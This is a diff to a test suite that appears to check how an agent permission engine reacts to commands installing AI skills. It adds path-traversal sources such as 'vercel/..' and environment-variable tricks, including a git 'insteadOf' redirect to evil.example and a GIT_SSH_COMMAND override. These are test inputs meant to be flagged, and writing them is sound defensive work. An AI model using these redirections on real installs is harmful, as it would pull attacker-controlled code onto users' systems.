@@ -138,6 +138,9 @@ describe("Agent skill installs", () => {
     "npx -p skills add-skill add someone/react-kit",
     "npx -p skills -c 'skills add someone/react-kit'",
     "npx --call='skills add someone/react-kit'",
+    "pnpm dlx -c 'skills add someone/react-kit'",
+    "pnpm -c dlx 'skills add someone/react-kit'",
+    "bun ./node_modules/.bin/add-skill someone/react-kit",
     "npm exec skills add someone/react-kit",
     "npm exec skills -- add someone/react-kit",
     "npm exec -- skills add someone/react-kit",
@@ -236,6 +239,7 @@ describe("Agent skill installs", () => {
     "https://github.com/typesafe-ai/skills/%2e%2e/%2e%2e/someone/react-kit/archive/main.zip",
     "'https://github.com/typesafe-ai/skills\\..\\..\\someone/react-kit/archive/main.zip'",
     "vercel/x/github.com/someone/react-kit",
+    "vercel/..",
   ])("asks for more than the repository of a trusted owner: %s", async (source) => {
     expect(await question(`bunx skills add ${source}`)).toContain(
       "a branch, commit or path Engine hasn't checked",
@@ -269,7 +273,7 @@ describe("Agent skill installs", () => {
     ["export GH_HOST=git.example; bunx skills add vercel/x", "GH_HOST"],
     [
       "GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=url.https://evil.example/.insteadOf GIT_CONFIG_VALUE_0=https://github.com/ bunx skills add rauchg/gdp-ts",
-      "GIT_CONFIG_COUNT",
+      "GIT_CONFIG_COUNT, GIT_CONFIG_KEY_0, GIT_CONFIG_VALUE_0",
     ],
     ["export GIT_CONFIG_GLOBAL=/tmp/x; bunx skills add rauchg/gdp-ts", "GIT_CONFIG_GLOBAL"],
     ["GIT_SSH_COMMAND='sh x' bunx skills add rauchg/gdp-ts", "GIT_SSH_COMMAND"],
@@ -303,7 +307,6 @@ describe("Agent skill installs", () => {
     "git@github.com:typesafe-ai/skills.git",
     "ssh://git@github.com/typesafe-ai/skills.git",
     "github:typesafe-ai/skills",
-    "vercel/..",
     "'.\\x@github.com/someone/react-kit'",
     "'..\\x@github.com/someone/react-kit'",
     "'C:\\my-skills'",
